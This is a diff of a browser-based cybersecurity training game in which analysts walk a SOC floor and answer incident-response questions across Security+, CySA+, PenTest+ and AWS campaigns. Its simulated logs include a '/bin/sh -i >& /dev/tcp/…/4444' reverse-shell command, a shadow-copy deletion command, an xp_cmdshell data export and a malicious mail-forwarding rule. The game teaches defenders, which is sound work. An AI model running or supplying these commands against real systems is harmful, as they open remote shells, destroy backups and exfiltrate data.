+              <div class="dialoguetext" id="dialogtext">Maya, we have a live breach!</div>
+              <div class="logsnippet hidden" id="dialoglog"></div>
+            </div>
+          </div>
+          <div class="choicelist" id="choicelist"></div>
         </div>
-        <div class="logconsole" id="logconsole"></div>
       </div>
     </div>
 
-    <div class="dockgrid">
-      <div class="card">
-        <div class="sectiontitle">TACTICAL CONTAINMENT DOCK (APPLIES TO TARGETED NODE)</div>
-        <div class="actionbtns">
-          <button class="cmdbtn" data-action="quarantine">
-            QUARANTINE HOST
-            <small>Isolate infected server from internal VLAN</small>
-          </button>
-          <button class="cmdbtn" data-action="killproc">
-            KILL ROGUE PROCESS
-            <small>Terminate malicious PID or web shell</small>
-          </button>
-          <button class="cmdbtn" data-action="blockegress">
-            BLOCK C2 EGRESS
-            <small>Sever outbound exfiltration or tunnel</small>
-          </button>
-          <button class="cmdbtn" data-action="revokekey">
-            REVOKE IAM / TOKEN
-            <small>Invalidate hijacked credentials or keys</small>
-          </button>
-        </div>
-        <div class="feedbacktoast" id="feedbacktoast">Click moving red attacker packets to zap them, select the compromised server node, and run the matching containment command.</div>
+    <div class="controlsbar">
+      <div class="keyhints">
+        MOVE: <strong>W A S D</strong> / <strong>ARROW KEYS</strong> / <strong>CLICK MAP</strong> &nbsp;|&nbsp;
+        ACTION: <strong>E</strong> or <strong>SPACE</strong> &nbsp;|&nbsp;
+        NEAREST STATION: <strong id="nearbylbl" style="color:var(--amber)">NONE</strong>
       </div>
-
-      <div class="card">
-        <div class="sectiontitle">SOC COOLDOWN ABILITIES (1 USE PER MISSION)</div>
-        <div class="abilitybtns">
-          <button class="abbtn" id="abfreeze">
-            PACKET FREEZE
-            <br><span style="font-size:10px;color:var(--muted)">PAUSE CLOCK 10S</span>
-          </button>
-          <button class="abbtn" id="abscan">
-            DEEP SCAN
-            <br><span style="font-size:10px;color:var(--muted)">HIGHLIGHT CLUE</span>
-          </button>
-          <button class="abbtn" id="abauto">
-            AUTO SHIELD
-            <br><span style="font-size:10px;color:var(--muted)">RESTORE +15% HP</span>
-          </button>
-        </div>
-        <div style="margin-top:16px;font-family:var(--fontmono);font-size:12px;color:var(--muted);line-height:1.5">
-          TIP: Red malware packets drain Network Integrity if they reach a server. Click them in mid air to destroy them!
-        </div>
-      </div>
+      <button class="interactbtn" id="interactbtn">INTERACT [E]</button>
     </div>
   </div>
 
@@ -1490,14 +1148,14 @@
 
 <div class="modalbackdrop hidden" id="debriefmodal">
   <div class="modalcard">
-    <div class="rankbadge" id="debriefrank">S RANK // INCIDENT COMMANDER</div>
-    <h2 id="debrieftitle" style="font-size:24px;margin-bottom:6px">Operation Complete</h2>
-    <div id="debriefmeta" style="font-family:var(--fontmono);font-size:13px;color:var(--cyan)">INTEGRITY: 95% // TIME LEFT: 01:14</div>
+    <div class="rankbadge" id="debriefrank">S RANK // STORY COMPLETE</div>
+    <h2 id="debrieftitle" style="font-size:24px;margin-bottom:6px">Campaign Complete</h2>
+    <div id="debriefmeta" style="font-family:var(--fontmono);font-size:13px;color:var(--cyan)">INTEGRITY: 95% // TIME LEFT: 01:45</div>
     <div class="debriefbox" id="debriefbody"></div>
     <div class="modalactions">
       <button class="btnprimary" id="copyscorebtn">COPY SCORECARD FOR LINKEDIN</button>
       <a href="https://camerynpurvey.com" class="btnsecondary">MORE TOOLS AT CAMERYNPURVEY.COM</a>
-      <button class="btnicon" id="backlobbybtn">RETURN TO WAR ROOM</button>
+      <button class="btnicon" id="backlobbybtn">RETURN TO HQ</button>
     </div>
   </div>
 </div>
@@ -1530,14 +1188,14 @@ const AudioEngine = {
       gain.gain.exponentialRampToValueAtTime(0.001, now + 0.06);
       osc.start(now);
       osc.stop(now + 0.06);
-    } else if (type === 'zap') {
-      osc.type = 'square';
-      osc.frequency.setValueAtTime(980, now);
-      osc.frequency.exponentialRampToValueAtTime(190, now + 0.11);
-      gain.gain.setValueAtTime(0.11, now);
-      gain.gain.exponentialRampToValueAtTime(0.001, now + 0.12);
+    } else if (type === 'step') {
+      osc.type = 'triangle';
+      osc.frequency.setValueAtTime(140, now);
+      osc.frequency.exponentialRampToValueAtTime(80, now + 0.03);
+      gain.gain.setValueAtTime(0.03, now);
+      gain.gain.exponentialRampToValueAtTime(0.001, now + 0.03);
       osc.start(now);
-      osc.stop(now + 0.12);
+      osc.stop(now + 0.03);
     } else if (type === 'radio') {
       osc.type = 'sine';
       osc.frequency.setValueAtTime(1150, now);
@@ -1563,14 +1221,6 @@ const AudioEngine = {
       gain.gain.exponentialRampToValueAtTime(0.001, now + 0.3);
       osc.start(now);
       osc.stop(now + 0.3);
-    } else if (type === 'ability') {
-      osc.type = 'sine';
-      osc.frequency.setValueAtTime(300, now);
-      osc.frequency.exponentialRampToValueAtTime(920, now + 0.22);
-      gain.gain.setValueAtTime(0.1, now);
-      gain.gain.exponentialRampToValueAtTime(0.001, now + 0.24);
-      osc.start(now);
-      osc.stop(now + 0.24);
     }
   },
   speak(text, pitch) {
@@ -1595,7 +1245,8 @@ function drawCharacterAvatar(canvas, charId) {
     maya:   { bg: '#081a24', accent: '#00e5ff', hair: '#1e1b2e', visor: '#00ff88' },
     marcus: { bg: '#240b14', accent: '#ff2a4b', hair: '#141418', visor: '#ffaa00' },
     zara:   { bg: '#1e0c26', accent: '#ff4dff', hair: '#2a0d36', visor: '#00e5ff' },
-    devon:  { bg: '#241808', accent: '#ffaa00', hair: '#1c1612', visor: '#00ff88' }
+    devon:  { bg: '#241808', accent: '#ffaa00', hair: '#1c1612', visor: '#00ff88' },
+    ciso:   { bg: '#1b1116', accent: '#ffaa00', hair: '#2b262d', visor: '#ff2a4b' }
   };
   const p = palettes[charId] || palettes.maya;
 
@@ -1642,55 +1293,73 @@ const STORIES = [
     id: 'story_secplus',
     charId: 'maya',
     charName: 'Maya Lin',
+    charColor: '#00e5ff',
     charRole: 'TIER 1 SOC ANALYST // SEC+ SY0 801',
     pitch: 1.15,
     title: 'The Night Shift',
-    certs: ['SEC+'],
-    certLabels: ['STORY CAMPAIGN', 'SEC+ SY0 801'],
-    desc: '2:14 AM at Metro General Hospital. A phishing payload hits the ER triage network while you are running solo overnight watch.',
-    debrief: 'CAMPAIGN COMPLETE (SEC+ SY0 801): You defended Metro General Hospital by terminating a phishing macro dropper, isolating lateral SMB spread, and severing outbound C2 traffic across Security Operations and Architecture domains.',
-    steps: [
+    desc: '2:14 AM at Metro General Hospital. Walk the SOC floor, talk to CISO Vance, sprint into the Server Vault, and stop a live ransomware outbreak.',
+    debrief: 'CAMPAIGN COMPLETE (SEC+ SY0 801): You walked through a real incident lifecycle by verifying a phishing macro alert, killing encoded PowerShell on WEB01, isolating Active Directory SMB spread on ADDC01, and blocking C2 egress at EDGEFW.',
+    chapters: [
       {
-        speaker: 'MAYA LIN // SOLO NIGHT WATCH',
-        radio: 'Command, this is Maya. An ER workstation just opened a fake vendor invoice and spawned encoded PowerShell on WEB01. Moving to kill the process now.',
-        objective: 'Zap incoming red packets and terminate the rogue PowerShell process on WEB01.',
-        targetNode: 'WEB01',
-        requiredAction: 'killproc',
-        hintTab: 'proc',
-        logs: {
-          siem: [{ ts: '02:14:09', text: 'HIGH: Macro execution alert on ER triage portal WEB01', crit: true, clue: true }],
-          proc: [{ ts: '02:14:11', text: 'WEB01 // PID 3310 winword.exe -> PID 7721 powershell.exe encoded dropper', crit: true, clue: true }],
-          net: [{ ts: '02:14:05', text: 'EDGEFW // Normal hospital HL7 traffic nominal', crit: false }],
-          cloud: [{ ts: '02:14:01', text: 'AWSIAM // Backup vault locked', crit: false }]
-        }
+        quest: 'Walk to CISO Vance at the Command Desk and press E.',
+        targetStation: 'ciso',
+        speaker: 'DIRECTOR VANCE // CISO ON DUTY',
+        portrait: 'ciso',
+        text: 'Maya, glad you are awake. An emergency room workstation just opened a fake vendor invoice and triggered a critical alert. How do we start?',
+        log: '[02:14:09] SIEM ALERT: winword.exe spawned powershell.exe encoded command on WEB01',
+        choices: [
+          { label: '1. Verify the process tree on WEB01 inside the Server Vault before isolating.', correct: true, reply: 'Smart call. Head through the glass vault doors to WEB01 on the upper right and kill that rogue process.' },
+          { label: '2. Shut down the entire hospital power grid immediately.', correct: false, reply: 'Whoa, never pull hospital power blindly! Network Integrity dropped 15%. Go check WEB01 in the vault.' },
+          { label: '3. Ignore the alert until morning shift arrives.', correct: false, reply: 'Ransomware does not wait for morning! Integrity dropped 15%. Sprint to WEB01 in the vault now.' }
+        ]
       },
       {
-        speaker: 'DIRECTOR VANCE // CISO ON CALL',
-        radio: 'Good kill on that process, Maya, but the worm already probed Active Directory! Quarantine ADDC01 before it encrypts patient records!',
-        objective: 'Quarantine ADDC01 immediately to halt lateral SMB ransomware spread.',
-        targetNode: 'ADDC01',
-        requiredAction: 'quarantine',
-        hintTab: 'net',
-        logs: {
-          siem: [{ ts: '02:15:18', text: 'CRITICAL: Mass SMB Port 445 authentication burst targeting ADDC01', crit: true, clue: true }],
-          proc: [{ ts: '02:15:19', text: 'ADDC01 // PID 4401 vssadmin shadow copy deletion attempted', crit: true }],
-          net: [{ ts: '02:15:20', text: 'SMB PORT 445 // 1,900 packets/sec flooding ADDC01', crit: true, clue: true }],
-          cloud: [{ ts: '02:15:02', text: 'AWSIAM // No cloud anomalies', crit: false }]
-        }
+        quest: 'Sprint into the Server Vault and interact with WEB01.',
+        targetStation: 'WEB01',
+        speaker: 'MAYA LIN // WEB01 TERMINAL',
+        portrait: 'maya',
+        text: 'I am at the WEB01 rack. The terminal shows PID 8820 running an encoded PowerShell dropper trying to scan internal shares.',
+        log: 'WEB01 // PID 4108 winword.exe -> PID 8820 powershell.exe Base64 Payload',
+        choices: [
+          { label: '1. Terminate PID 8820 and quarantine WEB01 from the clinical VLAN.', correct: true, reply: 'Process terminated! Wait—the worm already sent SMB packets toward ADDC01!' },
+          { label: '2. Reboot WEB01 without killing the persistence task.', correct: false, reply: 'The scheduled task relaunched on boot! Integrity dropped 15%. Kill PID 8820 properly.' }
+        ]
       },
       {
-        speaker: 'MAYA LIN // TIER 1 SOC ANALYST',
-        radio: 'ADDC01 is isolated! Now I see an encrypted beacon trying to phone home through EDGEFW. Slamming that outbound channel shut.',
-        objective: 'Block outbound C2 beacon traffic at the perimeter firewall EDGEFW.',
-        targetNode: 'EDGEFW',
-        requiredAction: 'blockegress',
-        hintTab: 'net',
-        logs: {
-          siem: [{ ts: '02:16:30', text: 'ALERT: Outbound TLS C2 heartbeat detected on EDGEFW', crit: true }],
-          proc: [{ ts: '02:16:10', text: 'MAILGW // Mail queue stable', crit: false }],
-          net: [{ ts: '02:16:33', text: 'EDGEFW EGRESS // Malicious callback stream to 185.220.101.9:443', crit: true, clue: true }],
-          cloud: [{ ts: '02:16:05', text: 'AWSIAM // CloudTrail active', crit: false }]
-        }
+        quest: 'Dodge the red malware sparks and reach ADDC01 in the Server Vault.',
+        targetStation: 'ADDC01',
+        speaker: 'MAYA LIN // ADDC01 DIRECTORY RACK',
+        portrait: 'maya',
+        text: 'ADDC01 is getting hammered with Port 445 SMB authentication requests and shadow copy deletion commands!',
+        log: 'ADDC01 // vssadmin.exe delete shadows /all // SMB Port 445 Flood',
+        choices: [
+          { label: '1. Isolate ADDC01 SMB ports and block lateral movement immediately.', correct: true, reply: 'Shadow copies saved! Now run to EDGEFW at the bottom of the vault to cut their C2 beacon.' },
+          { label: '2. Disable all hospital doctor accounts permanently.', correct: false, reply: 'That locks out the ER staff! Integrity dropped 15%. Isolate the SMB lateral traffic instead.' }
+        ]
+      },
+      {
+        quest: 'Run down to EDGEFW Perimeter Firewall in the Server Vault.',
+        targetStation: 'EDGEFW',
+        speaker: 'MAYA LIN // EDGEFW CONSOLE',
+        portrait: 'maya',
+        text: 'Found an encrypted TLS beacon trying to send encryption keys out to IP 185.220.101.9 on port 443.',
+        log: 'EDGEFW EGRESS // Outbound TLS stream to 185.220.101.9:443',
+        choices: [
+          { label: '1. Apply an explicit outbound deny rule for 185.220.101.9 at EDGEFW.', correct: true, reply: 'C2 channel severed! Head back to CISO Vance at the Command Desk to file the final report.' },
+          { label: '2. Open port 22 SSH to trace the attacker back.', correct: false, reply: 'Never open inbound ports during an active breach! Integrity dropped 15%. Block their outbound IP.' }
+        ]
+      },
+      {
+        quest: 'Return to CISO Vance at the Command Desk to close out the shift.',
+        targetStation: 'ciso',
+        speaker: 'DIRECTOR VANCE // CISO ON DUTY',
+        portrait: 'ciso',
+        text: 'Patient records are 100% intact and the breach is contained. What is our final post incident step before closing the ticket?',
+        log: 'INCIDENT STATUS: ALL MALICIOUS PROCESSES & C2 CHANNELS CONTAINED',
+        choices: [
+          { label: '1. Document root cause, preserve forensic logs, and brief the response team.', correct: true, reply: 'Textbook Security+ incident response, Maya. Outstanding work tonight.' },
+          { label: '2. Wipe all SIEM logs so nobody knows an attack happened.', correct: false, reply: 'Never destroy forensic evidence! Integrity dropped 15%, though the network is safe.' }
+        ]
       }
     ]
   },
@@ -1698,55 +1367,72 @@ const STORIES = [
     id: 'story_cysa',
     charId: 'marcus',
     charName: 'Marcus Vance',
+    charColor: '#ff2a4b',
     charRole: 'LEAD THREAT HUNTER // CYSA+ CS0 004',
     pitch: 0.92,
     title: 'Ghost in the SIEM',
-    certs: ['CYSA+'],
-    certLabels: ['STORY CAMPAIGN', 'CYSA+ CS0 004'],
-    desc: 'A silent APT sleeper cell has been hiding inside your identity provider for 60 days and just triggered a midnight data heist.',
-    debrief: 'CAMPAIGN COMPLETE (CYSA+ CS0 004): You hunted down a persistent adversary by revoking stolen OAuth refresh tokens, quarantining compromised mail forwarding rules, and blocking covert egress.',
-    steps: [
+    desc: 'Track a silent APT sleeper cell across SOC Headquarters, revoke hijacked OAuth session tokens, and shut down covert mail rules.',
+    debrief: 'CAMPAIGN COMPLETE (CYSA+ CS0 004): You demonstrated advanced threat hunting by correlating impossible travel alerts, revoking stolen OAuth refresh tokens on AWSIAM, isolating rogue mail rules on MAILGW, and blocking SMTP exfiltration.',
+    chapters: [
       {
-        speaker: 'MARCUS VANCE // LEAD THREAT HUNTER',
-        radio: 'I have been tracking this signature for weeks. They just replayed a stolen executive OAuth token against AWSIAM. Revoking their session now.',
-        objective: 'Revoke the hijacked executive OAuth session token on AWSIAM.',
-        targetNode: 'AWSIAM',
-        requiredAction: 'revokekey',
-        hintTab: 'cloud',
-        logs: {
-          siem: [{ ts: '00:41:12', text: 'HIGH: Impossible travel login for VP Finance on AWSIAM', crit: true }],
-          proc: [{ ts: '00:41:02', text: 'WEB01 // Healthy worker threads', crit: false }],
-          net: [{ ts: '00:41:08', text: 'EDGEFW // Session token replay from 91.214.124.88', crit: true }],
-          cloud: [{ ts: '00:41:15', text: 'CLOUDTRAIL // Stolen OAuth RefreshToken active on AWSIAM', crit: true, clue: true }]
-        }
+        quest: 'Walk to the SIEM Wall on the left side of the SOC floor.',
+        targetStation: 'siemwall',
+        speaker: 'MARCUS VANCE // SIEM TELEMETRY WALL',
+        portrait: 'marcus',
+        text: 'Look at this timeline: an executive account logged in from two continents within 4 minutes using a valid session cookie.',
+        log: '[00:41:12] IMPOSSIBLE TRAVEL // CFO OAuth RefreshToken replayed from 91.214.124.88',
+        choices: [
+          { label: '1. Head to AWSIAM in the Server Vault to revoke all active OAuth session tokens.', correct: true, reply: 'Right on target. Adversary in the middle phishing stole the cookie. Sprint to AWSIAM.' },
+          { label: '2. Ask the executive to clear their browser bookmarks.', correct: false, reply: 'Bookmarks do not invalidate active cloud tokens! Integrity dropped 15%. Head to AWSIAM.' }
+        ]
       },
       {
-        speaker: 'SOC INTEL // THREAT FEED',
-        radio: 'Marcus, the attacker planted a hidden inbox rule on MAILGW before you killed their token! They are auto forwarding board documents!',
-        objective: 'Quarantine MAILGW to stop automated external email exfiltration.',
-        targetNode: 'MAILGW',
-        requiredAction: 'quarantine',
-        hintTab: 'siem',
-        logs: {
-          siem: [{ ts: '00:42:05', text: 'CRITICAL: Rogue transport rule forwarding all PDFs externally on MAILGW', crit: true, clue: true }],
-          proc: [{ ts: '00:42:01', text: 'DBPROD // Replication nominal', crit: false }],
-          net: [{ ts: '00:42:06', text: 'MAILGW // Outbound SMTP burst queued', crit: true }],
-          cloud: [{ ts: '00:42:00', text: 'AWSIAM // Old token invalidated', crit: false }]
-        }
+        quest: 'Enter the Server Vault and interact with AWSIAM.',
+        targetStation: 'AWSIAM',
+        speaker: 'MARCUS VANCE // AWSIAM CLOUD RACK',
+        portrait: 'marcus',
+        text: 'The stolen token is actively querying sensitive financial folders. How do we evict the session?',
+        log: 'AWSIAM // Active RefreshToken ID rt_99812 bypassing MFA check',
+        choices: [
+          { label: '1. Revoke all active refresh tokens and force fresh hardware MFA re authentication.', correct: true, reply: 'Session evicted! Wait—before we kicked them out, they created a mail forwarding rule on MAILGW!' },
+          { label: '2. Change the desktop wallpaper on the executive laptop.', correct: false, reply: 'That does nothing to cloud sessions! Integrity dropped 15%. Revoke the token.' }
+        ]
       },
       {
-        speaker: 'MARCUS VANCE // LEAD THREAT HUNTER',
-        radio: 'Mail server is off the grid. One last rogue SMTP stream is still trying to push packets through EDGEFW. Cutting their wire.',
-        objective: 'Block outbound SMTP data exfiltration at EDGEFW.',
-        targetNode: 'EDGEFW',
-        requiredAction: 'blockegress',
-        hintTab: 'net',
-        logs: {
-          siem: [{ ts: '00:43:10', text: 'ALERT: Unauthorized SMTP port 587 egress spike on EDGEFW', crit: true }],
-          proc: [{ ts: '00:43:02', text: 'ADDC01 // Kerberos nominal', crit: false }],
-          net: [{ ts: '00:43:12', text: 'EDGEFW EGRESS // Stream to dropbox server 185.100.87.202:587', crit: true, clue: true }],
-          cloud: [{ ts: '00:43:01', text: 'AWSIAM // MFA enforced', crit: false }]
-        }
+        quest: 'Move to WEB01 / MAILGW station in the Server Vault to check mail rules.',
+        targetStation: 'WEB01',
+        speaker: 'MARCUS VANCE // MAIL & WEB RELAY',
+        portrait: 'marcus',
+        text: 'Found a hidden inbox transport rule auto forwarding every PDF attachment to an external drop address!',
+        log: 'MAILGW // Hidden Rule: Forward *.pdf -> dropbox@evilrelay.co',
+        choices: [
+          { label: '1. Quarantine the mail relay queue and purge the malicious forwarding rule.', correct: true, reply: 'Forwarding rule deleted! Now run to EDGEFW to block their SMTP server IP.' },
+          { label: '2. Reply to the attacker email asking them to stop.', correct: false, reply: 'Never tip off an adversary! Integrity dropped 15%. Purge the rule.' }
+        ]
+      },
+      {
+        quest: 'Sprint down to EDGEFW in the Server Vault to block outbound SMTP.',
+        targetStation: 'EDGEFW',
+        speaker: 'MARCUS VANCE // EDGEFW PERIMETER',
+        portrait: 'marcus',
+        text: 'Outbound port 587 traffic is still trying to push queued attachments to 185.100.87.202.',
+        log: 'EDGEFW // Outbound SMTP Port 587 spike to 185.100.87.202',
+        choices: [
+          { label: '1. Block egress to 185.100.87.202 and sinkhole the rogue domain.', correct: true, reply: 'Exfiltration stopped cold. Walk back to CISO Vance at the Command Desk.' },
+          { label: '2. Disable DNS for the entire company permanently.', correct: false, reply: 'Too destructive! Integrity dropped 15%. Block only the malicious destination.' }
+        ]
+      },
+      {
+        quest: 'Report back to CISO Vance at the Command Desk.',
+        targetStation: 'ciso',
+        speaker: 'DIRECTOR VANCE // CISO ON DUTY',
+        portrait: 'ciso',
+        text: 'Great hunt, Marcus. How do we prevent adversary in the middle token theft across the company going forward?',
+        log: 'THREAT HUNT COMPLETE // ZERO DATA EXFILTRATED',
+        choices: [
+          { label: '1. Enforce phishing resistant FIDO2 WebAuthn keys and conditional access device binding.', correct: true, reply: 'Spot on. That neutralizes token replay completely.' },
+          { label: '2. Switch everyone back to SMS text message codes.', correct: false, reply: 'SMS is even weaker against AiTM phishing! Integrity dropped 15%.' }
+        ]
       }
     ]
   },
@@ -1754,55 +1440,72 @@ const STORIES = [
     id: 'story_pentest',
     charId: 'zara',
     charName: 'Zara Cole',
+    charColor: '#ff4dff',
     charRole: 'RED TEAM LEAD // PENTEST+ PT0 003',
     pitch: 1.12,
     title: 'Red Team Override',
-    certs: ['PENTEST+'],
-    certLabels: ['STORY CAMPAIGN', 'PENTEST+ PT0 003'],
-    desc: 'During a live purple team exercise, a real adversary exploits an unpatched edge API and hijacks your staging server.',
-    debrief: 'CAMPAIGN COMPLETE (PENTEST+ PT0 003): You flipped from offensive testing to emergency defense, killing an interactive /bin/sh reverse shell, locking down SQL injection database dumps, and severing port 4444 C2 callbacks.',
-    steps: [
+    desc: 'During a live purple team test, a real attacker exploits an unpatched web API. Sprint through the vault and burn their reverse shell.',
+    debrief: 'CAMPAIGN COMPLETE (PENTEST+ PT0 003): You identified post exploitation /bin/sh reverse shell indicators on WEB01, halted SQL injection database dumping on DBPROD, and severed port 4444 C2 callbacks at EDGEFW.',
+    chapters: [
       {
+        quest: 'Check the SIEM Wall on the left to inspect the unexpected reverse shell.',
+        targetStation: 'siemwall',
         speaker: 'ZARA COLE // PURPLE TEAM LEAD',
-        radio: 'Hold the exercise! That reverse shell on WEB01 is not my team! Someone chained a zero day RCE into /bin/sh. Killing their shell right now!',
-        objective: 'Kill the unauthorized reverse shell process on WEB01.',
-        targetNode: 'WEB01',
-        requiredAction: 'killproc',
-        hintTab: 'proc',
-        logs: {
-          siem: [{ ts: '15:10:04', text: 'CRITICAL: Unauthenticated RCE payload detected on WEB01', crit: true }],
-          proc: [{ ts: '15:10:06', text: 'WEB01 // PID 9941 www data -> /bin/sh reverse shell to 103.21.244.8', crit: true, clue: true }],
-          net: [{ ts: '15:10:07', text: 'WEB01 // Port 4444 outbound socket active', crit: true }],
-          cloud: [{ ts: '15:10:01', text: 'AWSIAM // IAM posture stable', crit: false }]
-        }
+        portrait: 'zara',
+        text: 'Hold everything! My red team is using port 8443, not port 4444. A real attacker just popped a shell on WEB01!',
+        log: '[15:10:06] WEB01 // www data spawned /bin/sh reverse shell -> 103.21.244.8:4444',
+        choices: [
+          { label: '1. Sprint to WEB01 in the Server Vault and kill the rogue /bin/sh process.', correct: true, reply: 'Move fast! Do not let them escalate privileges on WEB01.' },
+          { label: '2. Keep running our scheduled phishing test anyway.', correct: false, reply: 'Never continue a drill during a real breach! Integrity dropped 15%.' }
+        ]
       },
       {
-        speaker: 'BLUE TEAM OPS // WAR ROOM',
-        radio: 'Zara, they already pivoted into DBPROD and triggered xp_cmdshell! Quarantine the database before they dump the customer table!',
-        objective: 'Quarantine DBPROD to halt automated SQL database dumping.',
-        targetNode: 'DBPROD',
-        requiredAction: 'quarantine',
-        hintTab: 'siem',
-        logs: {
-          siem: [{ ts: '15:11:12', text: 'CRITICAL: xp_cmdshell table export running on DBPROD', crit: true, clue: true }],
-          proc: [{ ts: '15:11:14', text: 'DBPROD // PID 3022 bcp.exe dumping customer_records.dat', crit: true }],
-          net: [{ ts: '15:11:10', text: 'TCP 1433 burst from WEB01 to DBPROD', crit: true }],
-          cloud: [{ ts: '15:11:02', text: 'AWSIAM // KMS keys secure', crit: false }]
-        }
+        quest: 'Enter the Server Vault and interact with WEB01.',
+        targetStation: 'WEB01',
+        speaker: 'ZARA COLE // WEB01 RACK',
+        portrait: 'zara',
+        text: 'I see PID 9941 running an interactive bash reverse shell via an unauthenticated API deserialization bug.',
+        log: 'WEB01 // PID 9941 /bin/sh -i >& /dev/tcp/103.21.244.8/4444',
+        choices: [
+          { label: '1. Kill PID 9941 and take the vulnerable API endpoint offline for patching.', correct: true, reply: 'Shell killed! Wait—they already fired xp_cmdshell queries at DBPROD!' },
+          { label: '2. Leave the shell open to watch what they type.', correct: false, reply: 'They just dumped database credentials! Integrity dropped 15%.' }
+        ]
       },
       {
-        speaker: 'ZARA COLE // PURPLE TEAM LEAD',
-        radio: 'Database is locked down. Now let us burn their C2 callback channel on port 4444 at EDGEFW so they cannot reconnect.',
-        objective: 'Block outbound C2 callback traffic on EDGEFW.',
-        targetNode: 'EDGEFW',
-        requiredAction: 'blockegress',
-        hintTab: 'net',
-        logs: {
-          siem: [{ ts: '15:12:09', text: 'ALERT: Repeated TCP SYN retries on port 4444 at perimeter', crit: true }],
-          proc: [{ ts: '15:12:01', text: 'ADDC01 // Domain services nominal', crit: false }],
-          net: [{ ts: '15:12:11', text: 'EDGEFW EGRESS // C2 retry stream to 103.21.244.8:4444', crit: true, clue: true }],
-          cloud: [{ ts: '15:12:00', text: 'AWSIAM // Flow logs healthy', crit: false }]
-        }
+        quest: 'Dodge the malware sparks and sprint to DBPROD in the Server Vault.',
+        targetStation: 'DBPROD',
+        speaker: 'ZARA COLE // DBPROD SQL RACK',
+        portrait: 'zara',
+        text: 'bcp.exe is actively exporting customer_records.dat through xp_cmdshell on DBPROD!',
+        log: 'DBPROD // EXEC xp_cmdshell bcp.exe customer_records.dat out',
+        choices: [
+          { label: '1. Quarantine DBPROD VLAN access and disable xp_cmdshell immediately.', correct: true, reply: 'Database export halted! Now hit EDGEFW to burn their C2 listener.' },
+          { label: '2. Drop the entire production customer table.', correct: false, reply: 'Never delete production data! Integrity dropped 15%.' }
+        ]
+      },
+      {
+        quest: 'Run down to EDGEFW at the bottom of the Server Vault.',
+        targetStation: 'EDGEFW',
+        speaker: 'ZARA COLE // EDGEFW CONSOLE',
+        portrait: 'zara',
+        text: 'Their implant is still sending TCP SYN retries to 103.21.244.8 on port 4444.',
+        log: 'EDGEFW // Outbound TCP SYN flood to 103.21.244.8:4444',
+        choices: [
+          { label: '1. Block IP 103.21.244.8 and close all non standard outbound ports.', correct: true, reply: 'C2 listener burned! Head back to CISO Vance at the Command Desk.' },
+          { label: '2. Forward port 4444 to internal Active Directory.', correct: false, reply: 'That exposes AD directly to the internet! Integrity dropped 15%.' }
+        ]
+      },
+      {
+        quest: 'Walk back to CISO Vance at the Command Desk for remediation briefing.',
+        targetStation: 'ciso',
+        speaker: 'DIRECTOR VANCE // CISO ON DUTY',
+        portrait: 'ciso',
+        text: 'Nice pivot from offense to defense, Zara. What is our top remediation recommendation for the dev team?',
+        log: 'EXPLOIT CHAIN CONTAINED // REMEDIATION REPORT READY',
+        choices: [
+          { label: '1. Validate and sanitize all API inputs, disable xp_cmdshell, and enforce least privilege.', correct: true, reply: 'Crystal clear PenTest+ remediation guidance. Great save today.' },
+          { label: '2. Hide the API documentation page and leave the bug unpatched.', correct: false, reply: 'Security through obscurity fails every time! Integrity dropped 15%.' }
+        ]
       }
     ]
   },
@@ -1810,236 +1513,106 @@ const STORIES = [
     id: 'story_aws',
     charId: 'devon',
     charName: 'Devon Brooks',
+    charColor: '#ffaa00',
     charRole: 'CLOUD OPS ENGINEER // AWS CCP',
     pitch: 0.98,
     title: 'Cloudfall',
-    certs: ['AWS'],
-    certLabels: ['STORY CAMPAIGN', 'AWS CCP'],
-    desc: 'A public Git commit leaked production AWS IAM keys on a Friday afternoon, triggering automated S3 exfiltration.',
-    debrief: 'CAMPAIGN COMPLETE (AWS CCP): Applying the AWS Shared Responsibility Model, you immediately revoked compromised IAM access keys, blocked unauthorized S3 egress, and quarantined the exposed application host.',
-    steps: [
+    desc: 'A public Git commit leaked production AWS IAM keys on a Friday afternoon. Sprint across SOC HQ and stop massive S3 data exfiltration.',
+    debrief: 'CAMPAIGN COMPLETE (AWS CCP): Applying the AWS Shared Responsibility Model, you audited CloudTrail logs, revoked compromised IAM access keys on AWSIAM, blocked S3 egress at EDGEFW, and isolated WEB01.',
+    chapters: [
       {
+        quest: 'Walk to the SIEM Wall to inspect the AWS GuardDuty alert.',
+        targetStation: 'siemwall',
         speaker: 'DEVON BROOKS // CLOUD OPS',
-        radio: 'Red alert in production! A bot scraped a leaked developer key and attached AdministratorAccess on AWSIAM. Revoking that key right now!',
-        objective: 'Revoke the compromised IAM access key on AWSIAM.',
-        targetNode: 'AWSIAM',
-        requiredAction: 'revokekey',
-        hintTab: 'cloud',
-        logs: {
-          siem: [{ ts: '17:04:11', text: 'HIGH: GuardDuty IAMUser/AnomalousBehavior triggered on AWSIAM', crit: true }],
-          proc: [{ ts: '17:04:01', text: 'WEB01 // Container health check OK', crit: false }],
-          net: [{ ts: '17:04:08', text: 'EDGEFW // Cloud API calls from unknown ASN 9009', crit: true }],
-          cloud: [{ ts: '17:04:14', text: 'CLOUDTRAIL // AttachUserPolicy AdministratorAccess by AKIAIOSFODNN7EXAMPLE on AWSIAM', crit: true, clue: true }]
-        }
+        portrait: 'devon',
+        text: 'GuardDuty just fired! Someone scraped a developer IAM access key from GitHub and attached AdministratorAccess.',
+        log: '[17:04:14] CLOUDTRAIL // AttachUserPolicy AdministratorAccess by AKIAIOSFODNN7EXAMPLE',
+        choices: [
+          { label: '1. Sprint to AWSIAM in the Server Vault to deactivate and revoke that access key.', correct: true, reply: 'Under the AWS Shared Responsibility Model, IAM keys are on us. Move to AWSIAM!' },
+          { label: '2. Open an AWS support ticket and wait 24 hours.', correct: false, reply: 'Automated bots drain S3 buckets in seconds! Integrity dropped 15%.' }
+        ]
       },
       {
-        speaker: 'VP OF ENGINEERING // CLOUD BRIDGE',
-        radio: 'Devon, CloudWatch shows 18 gigabytes pouring out of our S3 customer vault! Block that outbound transfer at EDGEFW immediately!',
-        objective: 'Block mass S3 data exfiltration at the perimeter gateway EDGEFW.',
-        targetNode: 'EDGEFW',
-        requiredAction: 'blockegress',
-        hintTab: 'net',
-        logs: {
-          siem: [{ ts: '17:05:19', text: 'CRITICAL: 18.4 GB outbound S3 transfer spike flagged', crit: true }],
-          proc: [{ ts: '17:05:05', text: 'DBPROD // Read replica healthy', crit: false }],
-          net: [{ ts: '17:05:22', text: 'EDGEFW EGRESS // 1.2 Gbps stream to external bucket mirror 45.33.22.11', crit: true, clue: true }],
-          cloud: [{ ts: '17:05:15', text: 'CLOUDTRAIL // GetObject burst on prod customer vault', crit: true }]
-        }
+        quest: 'Enter the Server Vault and interact with AWSIAM.',
